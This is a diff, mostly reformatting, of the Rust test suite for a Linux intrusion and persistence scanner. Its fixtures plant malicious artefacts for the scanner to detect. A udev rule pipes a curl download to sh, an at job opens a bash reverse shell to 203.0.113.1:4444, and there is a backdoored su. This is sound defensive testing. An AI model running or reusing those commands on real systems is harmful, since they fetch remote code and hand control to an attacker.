@@ -6,7 +6,8 @@ use scanner::config::{glob_match, Config};
 use scanner::external_tools::{parse_debsums, parse_lynis};
 use scanner::modules::common::analyze_command;
 use scanner::modules::net_proc::{
-    encode_hex_addr, missing_from_proc, parse_hex_addr, parse_proc_net, parse_sched_debug, parse_ss_listeners, stays_hidden, Proto,
+    encode_hex_addr, missing_from_proc, parse_hex_addr, parse_proc_net, parse_sched_debug, parse_ss_listeners,
+    stays_hidden, Proto,
 };
 use scanner::modules::persistence::{parse_authorized_key, parse_cron_line, parse_pam_line, parse_unit};
 use scanner::modules::{fs_perms, proc_audit, Collector, ScanCtx};
@@ -34,7 +35,8 @@ fn opts(modules: &[ModuleId]) -> ScanOptions {
 
 #[test]
 fn hex_addresses_round_trip_ipv4_and_ipv6() {
-    for s in ["127.0.0.1:53", "10.0.0.5:4444", "0.0.0.0:0", "[::1]:631", "[2001:db8::42]:443", "[::ffff:192.0.2.1]:22"] {
+    for s in ["127.0.0.1:53", "10.0.0.5:4444", "0.0.0.0:0", "[::1]:631", "[2001:db8::42]:443", "[::ffff:192.0.2.1]:22"]
+    {
         let a: SocketAddr = s.parse().expect("address");
         let v6 = matches!(a, SocketAddr::V6(_));
         assert_eq!(parse_hex_addr(&encode_hex_addr(&a), v6).expect("parse"), a, "{s}");
@@ -86,8 +88,10 @@ fn ports(list: &[(&str, u16)]) -> BTreeSet<(String, u16)> {
 #[test]
 fn ss_port_counts_as_hidden_only_when_proc_has_no_line_for_it() {
     // udp port 33101 connected to a peer meanwhile, tcp port 4444 has only a connection, no listener
-    let udp = "header\n   0: 0500000A:814D 0100007F:0035 01 00000000:00000000 00:00000000 00000000  1000        0 11 2 0 0\n";
-    let tcp = "header\n   0: 0500000A:115C 42710FCB:01BB 01 00000000:00000000 00:00000000 00000000  1000        0 12 2 0 0\n";
+    let udp =
+        "header\n   0: 0500000A:814D 0100007F:0035 01 00000000:00000000 00:00000000 00000000  1000        0 11 2 0 0\n";
+    let tcp =
+        "header\n   0: 0500000A:115C 42710FCB:01BB 01 00000000:00000000 00:00000000 00000000  1000        0 12 2 0 0\n";
     let mut sockets = parse_proc_net(udp, Proto::Udp).0;
     sockets.extend(parse_proc_net(tcp, Proto::Tcp).0);
     let ss = ports(&[("udp", 33101), ("tcp", 4444), ("udp", 5000)]);
@@ -147,7 +151,15 @@ fn detects_deleted_binary_and_tmp_exe() {
 
     let cfg = Config::default();
     let procs = snapshot(&sys);
-    let ctx = ScanCtx { sys: &sys, cfg: &cfg, deep_pid_scan: false, wallet_watch_secs: 0, privileged: true, processes: &procs, accounts: scanner::procinfo::read_accounts(&sys) };
+    let ctx = ScanCtx {
+        sys: &sys,
+        cfg: &cfg,
+        deep_pid_scan: false,
+        wallet_watch_secs: 0,
+        privileged: true,
+        processes: &procs,
+        accounts: scanner::procinfo::read_accounts(&sys),
+    };
     let mut col = Collector::default();
     proc_audit::run(&ctx, &mut col);
     let rules: Vec<&str> = col.findings.iter().map(|f| f.rule.as_str()).collect();
@@ -243,7 +255,15 @@ fn fs_walk_skips_virtual_paths() {
     fs::set_permissions(root.join("proc/1/fake"), fs::Permissions::from_mode(0o4755)).expect("chmod");
     let sys = SysRoot::new(root);
     let cfg = Config::default();
-    let ctx = ScanCtx { sys: &sys, cfg: &cfg, deep_pid_scan: false, wallet_watch_secs: 0, privileged: true, processes: &[], accounts: scanner::procinfo::read_accounts(&sys) };
+    let ctx = ScanCtx {
+        sys: &sys,
+        cfg: &cfg,
+        deep_pid_scan: false,
+        wallet_watch_secs: 0,
+        privileged: true,
+        processes: &[],
+        accounts: scanner::procinfo::read_accounts(&sys),
+    };
     let mut col = Collector::default();
     fs_perms::run(&ctx, &mut col);
     assert!(col.inventory.suid.is_empty(), "/proc should be skipped");
@@ -303,7 +323,10 @@ fn authorized_keys_options_and_comment() {
     assert!(k.has_option("no-pty"));
     assert_eq!(k.comment, "");
     assert!(k.fingerprint().expect("fingerprint").starts_with("SHA256:"));
-    let k2 = parse_authorized_key("ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIOMqqnkVzrm0SdG6UOoqKLsabgH5C9okWi0dh2l9GKJl anna@laptop").expect("key");
+    let k2 = parse_authorized_key(
+        "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIOMqqnkVzrm0SdG6UOoqKLsabgH5C9okWi0dh2l9GKJl anna@laptop",
+    )
+    .expect("key");
     assert_eq!(k2.comment, "anna@laptop");
     assert!(parse_authorized_key("# kommentar").is_none());
 }
@@ -333,7 +356,10 @@ fn whitelist_glob_and_toml_round_trip() {
 
 #[test]
 fn debsums_and_friends_parse() {
-    let f = parse_debsums("/usr/bin/ls\n/usr/share/doc/x/README\n", "debsums: missing file /usr/share/man/man1/a.1.gz (from a package)\n");
+    let f = parse_debsums(
+        "/usr/bin/ls\n/usr/share/doc/x/README\n",
+        "debsums: missing file /usr/share/man/man1/a.1.gz (from a package)\n",
+    );
     assert_eq!(f.len(), 3);
     assert!(f.iter().any(|x| x.rule == "EXT-DEBSUMS-CHANGED" && x.severity == Severity::Critical));
     assert!(f.iter().any(|x| x.rule == "EXT-DEBSUMS-CHANGED" && x.severity == Severity::Low));
@@ -368,9 +394,15 @@ fn nfs_callback_listener_is_low_and_shared_socket_reported_once() {
     write(root, "/proc/3243/stat", "3243 (NFSv4 callback) S 2 0 0 0 -1 2129984 0 0\n");
     write(root, "/proc/3243/status", "Name:\tNFSv4 callback\nTgid:\t3243\nPPid:\t2\nUid:\t0\t0\t0\t0\n");
     // systemd (PID 1) and rpcbind share port 111 through socket activation
-    for (pid, comm, exe, uid) in [(1u32, "systemd", "/usr/lib/systemd/systemd", 0u32), (885, "rpcbind", "/usr/sbin/rpcbind", 113)] {
+    for (pid, comm, exe, uid) in
+        [(1u32, "systemd", "/usr/lib/systemd/systemd", 0u32), (885, "rpcbind", "/usr/sbin/rpcbind", 113)]
+    {
         write(root, &format!("/proc/{pid}/stat"), &format!("{pid} ({comm}) S 1 0 0 0 -1 4194560 0 0\n"));
-        write(root, &format!("/proc/{pid}/status"), &format!("Name:\t{comm}\nTgid:\t{pid}\nPPid:\t1\nUid:\t{uid}\t{uid}\t{uid}\t{uid}\n"));
+        write(
+            root,
+            &format!("/proc/{pid}/status"),
+            &format!("Name:\t{comm}\nTgid:\t{pid}\nPPid:\t1\nUid:\t{uid}\t{uid}\t{uid}\t{uid}\n"),
+        );
         write(root, &format!("/proc/{pid}/cmdline"), &format!("{exe}\0"));
         symlink(exe, root.join(format!("proc/{pid}/exe"))).expect("exe");
         fs::create_dir_all(root.join(format!("proc/{pid}/fd"))).expect("fd");
@@ -392,11 +424,22 @@ fn whitelist_port_ranges_trusted_processes_and_hidden_findings() {
     assert!(!cfg.is_listen_allowed("tcp", 1765));
     assert!(!cfg.is_listen_allowed("udp", 22));
     assert!(cfg.is_listen_process_allowed("avahi-daemon", Some("/usr/sbin/avahi-daemon")));
-    assert!(!cfg.is_listen_process_allowed("avahi-daemon", Some("/tmp/avahi-daemon")), "a copy outside /usr is not trusted");
+    assert!(
+        !cfg.is_listen_process_allowed("avahi-daemon", Some("/tmp/avahi-daemon")),
+        "a copy outside /usr is not trusted"
+    );
     assert!(!cfg.is_listen_process_allowed("rpcbind", Some("/usr/sbin/rpcbind")), "rpcbind exposure is still reported");
-    assert!(cfg.is_listen_process_allowed("firefox-esr", Some("/usr/lib/firefox-esr/firefox-esr")), "browser UDP ports are normal");
+    assert!(
+        cfg.is_listen_process_allowed("firefox-esr", Some("/usr/lib/firefox-esr/firefox-esr")),
+        "browser UDP ports are normal"
+    );
 
-    let f = scanner::Finding::new(Severity::Low, "persistence", "PERS-SYSTEMD-LOCAL", "Locally created systemd unit: x.service");
+    let f = scanner::Finding::new(
+        Severity::Low,
+        "persistence",
+        "PERS-SYSTEMD-LOCAL",
+        "Locally created systemd unit: x.service",
+    );
     let mut hidden = Config::default();
     assert!(!hidden.suppresses(&f));
     hidden.ignore_findings.push(Config::finding_key(&f));
@@ -564,12 +607,20 @@ fn apt_upgrades_are_verified_and_only_other_changes_are_flagged() {
     // (made with the test's umask: only its owner may write to PAM's settings)
     fs::set_permissions(root.join("etc/pam.d/common-auth"), fs::Permissions::from_mode(0o644)).expect("chmod");
     let clean = run_scan(&sys, &Config::default(), &o, &|_| {});
-    assert_eq!(clean.summary.critical + clean.summary.high, 0, "{:?}", clean.findings.iter().map(|f| (&f.rule, f.severity)).collect::<Vec<_>>());
+    assert_eq!(
+        clean.summary.critical + clean.summary.high,
+        0,
+        "{:?}",
+        clean.findings.iter().map(|f| (&f.rule, f.severity)).collect::<Vec<_>>()
+    );
     assert!(refresh_upgraded(&clean, &base).expect("refresh") >= 2);
     suid(&root, "/usr/bin/su", "su with a backdoor");
     let again = run_scan(&sys, &Config::default(), &o, &|_| {});
     assert!(again.upgraded_files.is_empty(), "{:?}", again.upgraded_files);
-    assert!(again.findings.iter().any(|f| f.rule == "BASE-SUID-CHANGED" && f.evidence.contains("/usr/bin/su")), "tampering stays");
+    assert!(
+        again.findings.iter().any(|f| f.rule == "BASE-SUID-CHANGED" && f.evidence.contains("/usr/bin/su")),
+        "tampering stays"
+    );
 }
 
 #[test]
@@ -577,8 +628,14 @@ fn many_ports_of_one_program_become_one_finding() {
     let dir = tempfile::tempdir().expect("tempdir");
     let root = dir.path();
     let hdr = "  sl  local_address rem_address   st tx_queue rx_queue tr tm->when retrnsmt   uid  timeout inode\n";
-    let line = |i: u32, port: u16, inode: u32| format!("   {i}: 00000000:{port:04X} 00000000:0000 0A 00000000:00000000 00:00000000 00000000   113        0 {inode} 1 0 100 0 0 10 0\n");
-    write(root, "/proc/net/tcp", &format!("{hdr}{}{}{}", line(0, 53489, 701), line(1, 53711, 702), line(2, 40000, 703)));
+    let line = |i: u32, port: u16, inode: u32| {
+        format!("   {i}: 00000000:{port:04X} 00000000:0000 0A 00000000:00000000 00:00000000 00000000   113        0 {inode} 1 0 100 0 0 10 0\n")
+    };
+    write(
+        root,
+        "/proc/net/tcp",
+        &format!("{hdr}{}{}{}", line(0, 53489, 701), line(1, 53711, 702), line(2, 40000, 703)),
+    );
     write(root, "/proc/1965/stat", "1965 (rpc.statd) S 1 0 0 0 -1 4194560 0 0\n");
     write(root, "/proc/1965/status", "Name:\trpc.statd\nTgid:\t1965\nPPid:\t1\nUid:\t113\t113\t113\t113\n");
     write(root, "/proc/1965/cmdline", "/usr/sbin/rpc.statd\0");
@@ -590,7 +647,11 @@ fn many_ports_of_one_program_become_one_finding() {
     let report = run_scan(&SysRoot::new(root), &Config::default(), &opts(&[ModuleId::NetProc]), &|_| {});
     let f: Vec<_> = report.findings.iter().filter(|f| f.rule == "NET-LISTEN-UNKNOWN").collect();
     assert_eq!(f.len(), 1, "{f:?}");
-    assert!(f[0].title.contains("tcp/40000") && f[0].title.contains("tcp/53711") && f[0].title.contains("(rpc.statd)"), "{}", f[0].title);
+    assert!(
+        f[0].title.contains("tcp/40000") && f[0].title.contains("tcp/53711") && f[0].title.contains("(rpc.statd)"),
+        "{}",
+        f[0].title
+    );
     assert!(f[0].description.contains("NFS"), "{}", f[0].description);
     assert_eq!(f[0].evidence.matches("socket:").count(), 3);
 }
@@ -599,7 +660,12 @@ fn many_ports_of_one_program_become_one_finding() {
 fn random_ports_of_a_known_program_are_not_new_listeners() {
     use scanner::baseline::ListenerKey;
     use scanner::modules::net_proc::Connection;
-    let key = |proto: &str, port: u16, process: &str| ListenerKey { proto: proto.into(), port, process: process.into(), exe: String::new() };
+    let key = |proto: &str, port: u16, process: &str| ListenerKey {
+        proto: proto.into(),
+        port,
+        process: process.into(),
+        exe: String::new(),
+    };
     let conn = |proto: &str, port: u16, process: &str| Connection {
         proto: proto.into(),
         local_addr: "0.0.0.0".into(),
@@ -664,13 +730,25 @@ fn an_incomplete_baseline_is_completed_after_a_clean_root_scan() {
     use scanner::report::Report;
     let dir = tempfile::tempdir().expect("tempdir");
     let path = dir.path().join("baseline.json");
-    let mut quick = Report { running_as_root: true, scan_root: "/".into(), modules: vec!["net_proc".into(), "persistence".into()], ..Report::default() };
+    let mut quick = Report {
+        running_as_root: true,
+        scan_root: "/".into(),
+        modules: vec!["net_proc".into(), "persistence".into()],
+        ..Report::default()
+    };
     quick.finalize();
     Baseline::from_report(&quick).save(&path).expect("save");
-    let mut full = Report { running_as_root: true, scan_root: "/".into(), modules: ModuleId::CORE.iter().map(|m| m.id().to_string()).collect(), ..Report::default() };
+    let mut full = Report {
+        running_as_root: true,
+        scan_root: "/".into(),
+        modules: ModuleId::CORE.iter().map(|m| m.id().to_string()).collect(),
+        ..Report::default()
+    };
     full.finalize();
     match auto_save_to(&full, &path) {
-        AutoBaseline::Completed(_, parts) => assert_eq!(parts, vec!["proc_audit".to_string(), "fs_perms".to_string(), "desktop_session".to_string()]),
+        AutoBaseline::Completed(_, parts) => {
+            assert_eq!(parts, vec!["proc_audit".to_string(), "fs_perms".to_string(), "desktop_session".to_string()])
+        }
         other => panic!("{other:?}"),
     }
     assert!(Baseline::load(&path).expect("load").modules.iter().any(|m| m == "fs_perms"));
@@ -681,9 +759,15 @@ fn an_incomplete_baseline_is_completed_after_a_clean_root_scan() {
 fn several_updated_programs_become_one_restart_finding() {
     let dir = tempfile::tempdir().expect("tempdir");
     let root = dir.path();
-    for (pid, exe) in [(300u32, "/usr/libexec/flatpak-session-helper"), (301, "/usr/bin/firefox-esr"), (302, "/home/x/payload")] {
+    for (pid, exe) in
+        [(300u32, "/usr/libexec/flatpak-session-helper"), (301, "/usr/bin/firefox-esr"), (302, "/home/x/payload")]
+    {
         write(root, &format!("/proc/{pid}/stat"), &format!("{pid} (x) S 1 0 0 0 -1 4194560 0 0\n"));
-        write(root, &format!("/proc/{pid}/status"), &format!("Name:\tx\nTgid:\t{pid}\nPPid:\t1\nUid:\t1000\t1000\t1000\t1000\n"));
+        write(
+            root,
+            &format!("/proc/{pid}/status"),
+            &format!("Name:\tx\nTgid:\t{pid}\nPPid:\t1\nUid:\t1000\t1000\t1000\t1000\n"),
+        );
         write(root, &format!("/proc/{pid}/cmdline"), &format!("{exe}\0"));
         symlink(format!("{exe} (deleted)"), root.join(format!("proc/{pid}/exe"))).expect("exe");
     }
@@ -691,7 +775,11 @@ fn several_updated_programs_become_one_restart_finding() {
     let deleted: Vec<_> = report.findings.iter().filter(|f| f.rule == "PROC-DELETED").collect();
     assert_eq!(deleted.len(), 2, "{deleted:?}");
     let grouped = deleted.iter().find(|f| f.title.contains("need a restart")).expect("grouped");
-    assert!(grouped.title.contains("flatpak-session-helper") && grouped.title.contains("firefox-esr"), "{}", grouped.title);
+    assert!(
+        grouped.title.contains("flatpak-session-helper") && grouped.title.contains("firefox-esr"),
+        "{}",
+        grouped.title
+    );
     assert!(deleted.iter().any(|f| f.title.contains("/home/x/payload")));
 }
 
@@ -700,7 +788,11 @@ fn library_path_in_tmp_is_flagged_but_normal_ones_are_not() {
     let dir = tempfile::tempdir().expect("tempdir");
     let root = dir.path();
     write(root, "/etc/ld.so.conf", "include /etc/ld.so.conf.d/*.conf\n");
-    write(root, "/etc/ld.so.conf.d/x86_64-linux-gnu.conf", "# Multiarch\n/usr/local/lib/x86_64-linux-gnu\n/lib/x86_64-linux-gnu\n");
+    write(
+        root,
+        "/etc/ld.so.conf.d/x86_64-linux-gnu.conf",
+        "# Multiarch\n/usr/local/lib/x86_64-linux-gnu\n/lib/x86_64-linux-gnu\n",
+    );
     write(root, "/etc/ld.so.conf.d/zz.conf", "/dev/shm/.lib\n");
     let report = run_scan(&SysRoot::new(root), &Config::default(), &opts(&[ModuleId::Persistence]), &|_| {});
     let f: Vec<_> = report.findings.iter().filter(|f| f.rule == "PERS-LDCONF").collect();
@@ -716,7 +808,13 @@ fn files_an_older_version_did_not_track_are_not_high_and_get_added() {
     let dir = tempfile::tempdir().expect("tempdir");
     let path = dir.path().join("baseline.json");
     let core: Vec<String> = ModuleId::CORE.iter().map(|m| m.id().to_string()).collect();
-    let mut old = Report { running_as_root: true, scan_root: "/".into(), version: "0.2.0".into(), modules: core.clone(), ..Report::default() };
+    let mut old = Report {
+        running_as_root: true,
+        scan_root: "/".into(),
+        version: "0.2.0".into(),
+        modules: core.clone(),
+        ..Report::default()
+    };
     old.finalize();
     Baseline::from_report(&old).save(&path).expect("save");
 
@@ -728,7 +826,8 @@ fn files_an_older_version_did_not_track_are_not_high_and_get_added() {
     assert_eq!(f.len(), 1);
     assert_eq!(f[0].severity, Severity::Low, "new to the baseline, not suspicious");
 
-    let mut now = Report { running_as_root: true, scan_root: "/".into(), modules: core, inventory: inv, ..Report::default() };
+    let mut now =
+        Report { running_as_root: true, scan_root: "/".into(), modules: core, inventory: inv, ..Report::default() };
     now.finalize();
     base.save(&path).expect("save");
     assert!(matches!(auto_save_to(&now, &path), AutoBaseline::Completed(..)));
@@ -755,7 +854,10 @@ fn libvirt_dnsmasq_is_not_an_unknown_listener() {
 
 #[test]
 fn lynis_suggestions_are_listed_and_many_debsums_docs_are_grouped() {
-    let f = parse_lynis("", "suggestion[]=AUTH-9286|Configure minimum password age|\nsuggestion[]=BOOT-5264|Harden the boot service|\n");
+    let f = parse_lynis(
+        "",
+        "suggestion[]=AUTH-9286|Configure minimum password age|\nsuggestion[]=BOOT-5264|Harden the boot service|\n",
+    );
     assert!(f[0].evidence.contains("AUTH-9286: Configure minimum password age"), "{}", f[0].evidence);
     let g = parse_debsums("/usr/share/doc/a/x\n/usr/share/doc/b/y\n/usr/share/doc/c/z\n/usr/bin/ls\n", "");
     assert_eq!(g.len(), 2, "one program finding + one grouped finding");
@@ -787,7 +889,10 @@ fn an_old_whitelist_gets_new_defaults_but_keeps_the_persons_changes() {
     assert!(entries.iter().any(|e| e == "allowed_listen_processes: firefox-esr"), "{entries:?}");
     assert!(backup.exists());
     let text = fs::read_to_string(&path).expect("read");
-    assert!(text.contains("# my own comment") && text.contains("my-own-service") && text.contains("tcp/8123"), "{text}");
+    assert!(
+        text.contains("# my own comment") && text.contains("my-own-service") && text.contains("tcp/8123"),
+        "{text}"
+    );
     let cfg = Config::load(&path).expect("load");
     assert!(cfg.report_loopback_listeners, "own settings kept");
     assert!(cfg.allowed_listen_processes.iter().any(|p| p == "firefox-esr"));
@@ -818,7 +923,11 @@ fn whitelist_updates_can_be_switched_off_and_a_missing_file_is_created() {
     let broken = dir.path().join("broken.toml");
     fs::write(&broken, "allowed_listen_ports = oops").expect("write");
     assert!(update_file(&broken).is_err());
-    assert_eq!(fs::read_to_string(&broken).expect("read"), "allowed_listen_ports = oops", "a broken file is never rewritten");
+    assert_eq!(
+        fs::read_to_string(&broken).expect("read"),
+        "allowed_listen_ports = oops",
+        "a broken file is never rewritten"
+    );
 }
 
 #[test]
@@ -826,7 +935,10 @@ fn login_lines_are_parsed_and_cannot_be_spoofed_by_user_names() {
     use scanner::modules::auth_logs::{parse_line, Kind};
     let e = parse_line("2026-11-25T10:00:00+0100 laptop sshd-session[12]: Failed password for invalid user oracle from 198.51.100.7 port 5000 ssh2").expect("ssh");
     assert_eq!((e.kind, e.user.as_str(), e.source.as_str()), (Kind::SshFailed, "oracle", "198.51.100.7"));
-    let e = parse_line("Nov 25 10:00:01 laptop sshd[13]: Accepted publickey for anna from 192.168.1.5 port 22 ssh2: ED25519 SHA256:x").expect("accepted");
+    let e = parse_line(
+        "Nov 25 10:00:01 laptop sshd[13]: Accepted publickey for anna from 192.168.1.5 port 22 ssh2: ED25519 SHA256:x",
+    )
+    .expect("accepted");
     assert_eq!(e.kind, Kind::SshAccepted { method: "publickey".into() });
     assert_eq!(e.time, "Nov 25 10:00:01");
     // a user name made to look like a success is still an invalid-user attempt from the real address
@@ -835,15 +947,21 @@ fn login_lines_are_parsed_and_cannot_be_spoofed_by_user_names() {
     assert_eq!(e.source, "198.51.100.9");
     let e = parse_line("2026-11-25T10:00:03+0100 h sudo[2]:     bob : 3 incorrect password attempts ; TTY=pts/0 ; PWD=/ ; USER=root ; COMMAND=/bin/ls").expect("wrong password");
     assert_eq!((e.kind, e.user.as_str()), (Kind::SudoWrongPassword { attempts: 3 }, "bob"));
-    let e = parse_line("2026-11-25T10:00:04+0100 h sudo:  eve : user NOT in sudoers ; TTY=pts/1 ; USER=root ; COMMAND=/bin/sh").expect("denied");
+    let e = parse_line(
+        "2026-11-25T10:00:04+0100 h sudo:  eve : user NOT in sudoers ; TTY=pts/1 ; USER=root ; COMMAND=/bin/sh",
+    )
+    .expect("denied");
     assert_eq!(e.kind, Kind::SudoDenied);
     let e = parse_line("2026-11-25T10:00:05+0100 h su[3]: FAILED SU (to root) bob on pts/0").expect("switch user");
     assert_eq!(e.kind, Kind::SuFailed { target: "root".into() });
     let e = parse_line("2026-11-25T10:00:06+0100 h sddm-helper[4]: pam_unix(sddm:auth): authentication failure; logname= uid=0 euid=0 tty= ruser= rhost=  user=anna").expect("desktop");
     assert_eq!((e.kind, e.user.as_str()), (Kind::LocalFailed { service: "sddm".into() }, "anna"));
     // SSH PAM lines are not counted twice; ordinary lines are ignored
-    assert!(parse_line("2026-11-25T10:00:07+0100 h sshd[5]: pam_unix(sshd:auth): authentication failure; user=x").is_none());
-    assert!(parse_line("2026-11-25T10:00:08+0100 h CRON[6]: pam_unix(cron:session): session opened for user root").is_none());
+    assert!(
+        parse_line("2026-11-25T10:00:07+0100 h sshd[5]: pam_unix(sshd:auth): authentication failure; user=x").is_none()
+    );
+    assert!(parse_line("2026-11-25T10:00:08+0100 h CRON[6]: pam_unix(cron:session): session opened for user root")
+        .is_none());
     assert!(parse_line("garbage").is_none());
 }
 
@@ -853,7 +971,9 @@ fn login_findings_have_sensible_levels() {
     let root = dir.path();
     let mut log = String::new();
     for i in 0..3 {
-        log.push_str(&format!("2026-11-25T09:00:0{i}+0100 h sshd[1]: Failed password for anna from 192.168.1.20 port 1 ssh2\n"));
+        log.push_str(&format!(
+            "2026-11-25T09:00:0{i}+0100 h sshd[1]: Failed password for anna from 192.168.1.20 port 1 ssh2\n"
+        ));
     }
     log.push_str("2026-11-25T09:01:00+0100 h sshd[1]: Accepted password for anna from 192.168.1.20 port 1 ssh2\n");
     log.push_str("2026-11-25T09:02:00+0100 h sudo[2]: bob : 1 incorrect password attempt ; TTY=pts/0 ; USER=root ; COMMAND=/bin/ls\n");
@@ -861,13 +981,16 @@ fn login_findings_have_sensible_levels() {
     let report = run_scan(&SysRoot::new(root), &Config::default(), &opts(&[ModuleId::AuthLogs]), &|_| {});
     assert!(!report.has_rule("AUTH-SSH-SUCCESS-AFTER-FAIL"), "three typos then success is normal");
     assert!(!report.has_rule("AUTH-SSH-BRUTEFORCE"));
-    let low: Vec<_> = report.findings.iter().filter(|f| f.rule == "AUTH-SSH-FAILED" || f.rule == "AUTH-SUDO-FAILED").collect();
+    let low: Vec<_> =
+        report.findings.iter().filter(|f| f.rule == "AUTH-SSH-FAILED" || f.rule == "AUTH-SUDO-FAILED").collect();
     assert_eq!(low.len(), 2, "{:?}", report.findings);
     assert!(low.iter().all(|f| f.severity == Severity::Low));
 
     // many guesses and then a success is critical
     for i in 0..20 {
-        log.push_str(&format!("2026-11-25T10:00:{i:02}+0100 h sshd[1]: Failed password for root from 203.0.113.5 port 1 ssh2\n"));
+        log.push_str(&format!(
+            "2026-11-25T10:00:{i:02}+0100 h sshd[1]: Failed password for root from 203.0.113.5 port 1 ssh2\n"
+        ));
     }
     log.push_str("2026-11-25T10:05:00+0100 h sshd[1]: Accepted password for root from 203.0.113.5 port 1 ssh2\n");
     write(root, "/var/log/auth.log", &log);
@@ -910,8 +1033,15 @@ fn kernel_modules_and_settings() {
     assert!(found(&report, "KERN-MODULE-HIDDEN").title.contains("ghost"));
     assert_eq!(found(&report, "KERN-ROOTKIT-NAME").severity, Severity::Critical);
     let untrusted = found(&report, "KERN-MODULE-UNTRUSTED");
-    assert!(untrusted.evidence.contains("evil_driver") && !untrusted.evidence.contains("nvidia"), "{}", untrusted.evidence);
-    assert!(report.findings.iter().any(|f| f.rule == "KERN-SYSCTL" && f.title.contains("core_pattern") && f.severity == Severity::Critical));
+    assert!(
+        untrusted.evidence.contains("evil_driver") && !untrusted.evidence.contains("nvidia"),
+        "{}",
+        untrusted.evidence
+    );
+    assert!(report
+        .findings
+        .iter()
+        .any(|f| f.rule == "KERN-SYSCTL" && f.title.contains("core_pattern") && f.severity == Severity::Critical));
     assert!(report.findings.iter().any(|f| f.rule == "KERN-SYSCTL" && f.title.contains("randomize_va_space")));
     assert!(!report.findings.iter().any(|f| f.title.contains("kernel.modprobe")), "the default modprobe path is fine");
     assert_eq!(report.findings.iter().filter(|f| f.rule == "KERN-MODPROBE-CMD").count(), 1);
@@ -920,15 +1050,32 @@ fn kernel_modules_and_settings() {
 #[test]
 fn network_extras_dns_hosts_arp_routes_and_outbound() {
     use scanner::modules::netwatch::is_public;
-    assert!(is_public(&"203.0.113.9".parse().expect("ip")) && !is_public(&"192.168.1.1".parse().expect("ip")) && !is_public(&"100.111.1.1".parse().expect("ip")));
+    assert!(
+        is_public(&"203.0.113.9".parse().expect("ip"))
+            && !is_public(&"192.168.1.1".parse().expect("ip"))
+            && !is_public(&"100.111.1.1".parse().expect("ip"))
+    );
     let dir = tempfile::tempdir().expect("tempdir");
     let root = dir.path();
     let hdr = "  sl  local_address rem_address   st tx_queue rx_queue tr tm->when retrnsmt   uid  timeout inode\n";
     let line = |i: u32, remote: &str, inode: u32| {
         let r: SocketAddr = remote.parse().expect("addr");
-        format!("   {i}: {} {} 01 00000000:00000000 00:00000000 00000000     0        0 {inode} 1 0 100 0 0 10 0\n", encode_hex_addr(&"10.0.0.2:45000".parse().expect("addr")), encode_hex_addr(&r))
+        format!(
+            "   {i}: {} {} 01 00000000:00000000 00:00000000 00000000     0        0 {inode} 1 0 100 0 0 10 0\n",
+            encode_hex_addr(&"10.0.0.2:45000".parse().expect("addr")),
+            encode_hex_addr(&r)
+        )
     };
-    write(root, "/proc/net/tcp", &format!("{hdr}{}{}{}", line(0, "93.184.216.34:6881", 901), line(1, "93.184.216.34:443", 902), line(2, "45.33.1.1:53", 903)));
+    write(
+        root,
+        "/proc/net/tcp",
+        &format!(
+            "{hdr}{}{}{}",
+            line(0, "93.184.216.34:6881", 901),
+            line(1, "93.184.216.34:443", 902),
+            line(2, "45.33.1.1:53", 903)
+        ),
+    );
     write(root, "/proc/700/stat", "700 (agent) S 1 0 0 0 -1 4194560 0 0\n");
     write(root, "/proc/700/status", "Name:\tagent\nTgid:\t700\nPPid:\t1\nUid:\t0\t0\t0\t0\n");
     write(root, "/proc/700/cmdline", "/opt/agent/agent\0");
@@ -970,7 +1117,11 @@ fn udev_at_jobs_keys_and_account_changes() {
     write(&root, "/etc/group", "root:x:0:\nsudo:x:27:www-data\nwww-data:x:33:\n");
     write(&root, "/etc/shadow", "root:$y$abc:1::\nwww-data:$y$new:1::\neve:$y$x:1::\n_apt:*:1::\n");
     write(&root, "/etc/udev/rules.d/99-x.rules", "ACTION==\"add\", RUN+=\"/bin/sh -c 'curl http://x/y | sh'\"\n");
-    write(&root, "/var/spool/cron/atjobs/a0001", "#!/bin/sh\nexport HOME='/home/x'\ncd /home/x\nbash -i >& /dev/tcp/203.0.113.1/4444 0>&1\n");
+    write(
+        &root,
+        "/var/spool/cron/atjobs/a0001",
+        "#!/bin/sh\nexport HOME='/home/x'\ncd /home/x\nbash -i >& /dev/tcp/203.0.113.1/4444 0>&1\n",
+    );
     write(&root, "/etc/ssl/private/server.key", "key");
     fs::set_permissions(root.join("etc/ssl/private/server.key"), fs::Permissions::from_mode(0o644)).expect("chmod");
     let report = run_scan(&sys, &Config::default(), &ScanOptions { baseline_compare: Some(base), ..o }, &|_| {});
@@ -1021,16 +1172,22 @@ fn log_and_time_integrity_and_account_events() {
     assert_eq!((e.kind, e.user.as_str()), (Kind::Created { what: "user" }, "eve"));
     let e = parse_line("2026-01-02T10:00:01+01:00 h usermod[2]: add 'eve' to group 'sudo'").expect("usermod");
     assert_eq!(e.kind, Kind::GroupAdded { group: "sudo".into() });
-    let e = parse_line("2026-01-02T10:00:02+01:00 h gpasswd[3]: user eve added by root to group docker").expect("gpasswd");
+    let e =
+        parse_line("2026-01-02T10:00:02+01:00 h gpasswd[3]: user eve added by root to group docker").expect("gpasswd");
     assert_eq!(e.kind, Kind::GroupAdded { group: "docker".into() });
 
     let dir = tempfile::tempdir().expect("tempdir");
     let root = dir.path();
     fs::create_dir_all(root.join("home/eve")).expect("mkdir");
     symlink("/dev/null", root.join("home/eve/.bash_history")).expect("link");
-    write(root, "/var/log/auth.log", "2026-01-02T10:00:00+01:00 h usermod[2]: add 'eve' to group 'sudo'\n2026-01-02T06:00:00+01:00 h CRON[1]: x\n");
+    write(
+        root,
+        "/var/log/auth.log",
+        "2026-01-02T10:00:00+01:00 h usermod[2]: add 'eve' to group 'sudo'\n2026-01-02T06:00:00+01:00 h CRON[1]: x\n",
+    );
     fs::write(root.join("var/log/wtmp"), [0u8; 100]).expect("wtmp");
-    let report = run_scan(&SysRoot::new(root), &Config::default(), &opts(&[ModuleId::Integrity, ModuleId::AuthLogs]), &|_| {});
+    let report =
+        run_scan(&SysRoot::new(root), &Config::default(), &opts(&[ModuleId::Integrity, ModuleId::AuthLogs]), &|_| {});
     found(&report, "INT-LOG-DEVNULL");
     found(&report, "INT-TIME-BACKWARDS");
     assert_eq!(found(&report, "INT-WTMP").severity, Severity::Medium);
@@ -1042,7 +1199,11 @@ fn logs_are_read_four_weeks_back_and_no_further() {
     use scanner::modules::common::{log_line_time, recent_lines};
     assert_eq!(Config::default().log_days, 28);
     let reference = jiff::civil::date(2026, 1, 10).at(12, 0, 0, 0);
